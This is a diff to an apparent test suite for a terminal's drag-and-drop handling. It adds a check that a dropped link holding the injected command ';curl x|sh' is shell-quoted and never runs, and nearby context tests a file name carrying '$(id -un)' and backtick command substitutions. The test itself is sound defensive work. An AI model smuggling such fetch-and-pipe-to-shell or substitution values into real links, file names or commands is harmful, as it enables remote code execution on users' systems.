@@ -5044,6 +5044,8 @@ def scenario_terminal_drops():
     TEXT = "echo one-$((5+5))\necho two-$((1+1))"
     want_odd = "'" + str(folder) + "/it'\\''s a $(id -un) `id` '$'\\x0A''x.txt' "
     want_two = f"'{two[0]}' '{folder}/third'\\''s.txt' "
+    LINK = "https://public.test:8443/drop;curl x|sh"
+    want_link = f"'{LINK}' "
     src_out = WORK / f"w1-drops-source-{time.time_ns()}.log"
     seen = {"drags": []}
 
@@ -5058,7 +5060,7 @@ def scenario_terminal_drops():
     def drive(st):
         wid = window_id()
         env = clean_env({"SPIKE_SECONDS": "300", "SPIKE_FILE": str(odd), "SPIKE_FILES": "\n".join(map(str, two)),
-                         "SPIKE_TEXT": TEXT})
+                         "SPIKE_TEXT": TEXT, "SPIKE_LINK": LINK})
         src = subprocess.Popen(["dbus-run-session", "--", str(DRAG_SOURCE)], env=env, cwd=str(WORK),
                                stdout=open(src_out, "w"), stderr=subprocess.DEVNULL, start_new_session=True)
         try:
@@ -5074,7 +5076,7 @@ def scenario_terminal_drops():
             if not (new_terminal(st) and screen_until(st, lambda t: t.strip(), "the shell's prompt")):
                 return
             items = {"native": (fo[0] + 200, fo[1] + 20), "natives": (fo[0] + 200, fo[1] + 60),
-                     "text": (fo[0] + 200, fo[1] + 180)}
+                     "text": (fo[0] + 200, fo[1] + 180), "link": (fo[0] + 200, fo[1] + 220)}
             # The terminal's left part, away from the source's windows.
             tx, ty = bo[0] + 300, bo[1] + 600
 
@@ -5119,6 +5121,17 @@ def scenario_terminal_drops():
                 seen["text"]["before"] = screen_after(st, p["t"], 1.0, "1 s after the text's paste")
             st.send("type", "\r")
             seen["text"]["after"] = screen_until(st, lambda t: "one-10" in t and "two-2" in t, "both lines' output")
+            # 4. A link holding `;curl x|sh`, after a typed printf, with a
+            # curl that says so if it ever runs.
+            st.send("type", "curl() { echo CURL-$((1+1))-RAN; }; clear; printf '[%s]\\n' ")
+            screen_until(st, lambda t: flat(t).rstrip().endswith("printf '[%s]\\n'"), "the typed printf")
+            p = dropped("link")
+            if not p:
+                return
+            seen["link"]["before"] = screen_until(st, lambda t: want_link.strip() in flat(t), "the quoted link")
+            seen["link"]["quiet"] = screen_after(st, p["t"], 1.0, "1 s after the link's paste")
+            st.send("type", "; echo status3-$?\r")
+            seen["link"]["after"] = screen_until(st, lambda t: re.search(r"^status3-\d", t, re.M), "printf's status")
         finally:
             src.terminate()
             wait_proc(src, "the drag source")
@@ -5133,10 +5146,11 @@ def scenario_terminal_drops():
             continue
         ends.append((m.get("id"), m.get("dropEffect")))
     kinds = [k for k, *_ in seen["drags"]]
-    check("terminal drops: control: the three drags were made and ended (the odd file, two files, two lines)",
-          kinds == ["native", "natives", "text"] and all(ok for _, ok, _, _ in seen["drags"]), seen["drags"])
+    check("terminal drops: control: the four drags were made and ended (the odd file, two files, two lines, a link)",
+          kinds == ["native", "natives", "text", "link"] and all(ok for _, ok, _, _ in seen["drags"]), seen["drags"])
     check("terminal drops: the source is told each drop was copied",
-          ends == [("s-native-file", "copy"), ("s-native-files", "copy"), ("s-native-text", "copy")], ends)
+          ends == [("s-native-file", "copy"), ("s-native-files", "copy"), ("s-native-text", "copy"),
+                   ("s-native-link", "copy")], ends)
     refused = [e for e in ev if e["event"] == "drag-refused" and e["detail"].get("view") == "terminal"]
     check("terminal drops: the terminal refuses none of them (no drag-refused)", not refused, refused[:3])
     g = lambda k, f: (seen.get(k) or {}).get(f) or ""
@@ -5164,6 +5178,16 @@ def scenario_terminal_drops():
           and "two-2" not in g("text", "before"), g("text", "before")[-400:])
     check("D221: ... and both lines run after Enter", "one-10" in g("text", "after") and "two-2" in g("text", "after"),
           g("text", "after")[-400:])
+    lk = seen.get("link") or {}
+    check("D221 (the Human, 2026-12-08): a dropped link reaches the paste guard quoted for the shell, a space after it",
+          (lk.get("drop") or {}).get("bytes") == len(want_link.encode()), (lk.get("drop"), lk.get("paste")))
+    check("D221: ... it shows at the prompt as one single-quoted word, `;curl x|sh` inside it, and nothing runs "
+          "before Enter", want_link.strip() in flat(g("link", "before")) and "CURL-2-RAN" not in g("link", "quiet")
+          and "[" + LINK + "]" not in g("link", "quiet"), g("link", "quiet")[-400:])
+    out = re.findall(r"^\[.*\]$", g("link", "after"), re.M)
+    check("D221: ... and after Enter it comes back exactly, as one argument, and curl never ran",
+          out == ["[" + LINK + "]"] and "CURL-2-RAN" not in g("link", "after") and "status3-0" in g("link", "after"),
+          g("link", "after")[-400:])
 
 
 def scenario_terminal_drops_sh():
@@ -10485,7 +10509,7 @@ def scenario_outside_drops():
     refuses them. W1 (D221): the terminal takes each (drag-over, never
     drag-refused; the source told copy), and each reaches it as the text it
     types (terminal-drop: the text, the file URI's and the native file's
-    quoted paths, the link's address); terminal-drops has the rest.
+    quoted paths, the link's address quoted too); terminal-drops has the rest.
     The drag source is the T1 spike's source window (a second process), and
     the source is told no drop happened on the pane. Each drag is matched to the item
     the source reports it ended, so a moved layout can't swap them.
@@ -10986,7 +11010,7 @@ def scenario_outside_drops():
             continue
         if view == "terminal":
             # W1 (D221): the terminal takes each, as the text it pastes.
-            typed = {"text": "outside-text", "file": "'/etc/hostname' ", "link": "https://example.invalid/outside",
+            typed = {"text": "outside-text", "file": "'/etc/hostname' ", "link": "'https://example.invalid/outside' ",
                      "native": f"'{dropped}' "}[kind]
             took = [e["detail"] for e in ev if e["event"] == "terminal-drop" and t0 <= e["t"]
                     and e["t"] <= t1 + WAIT and e["detail"].get("entry") == "e5"]
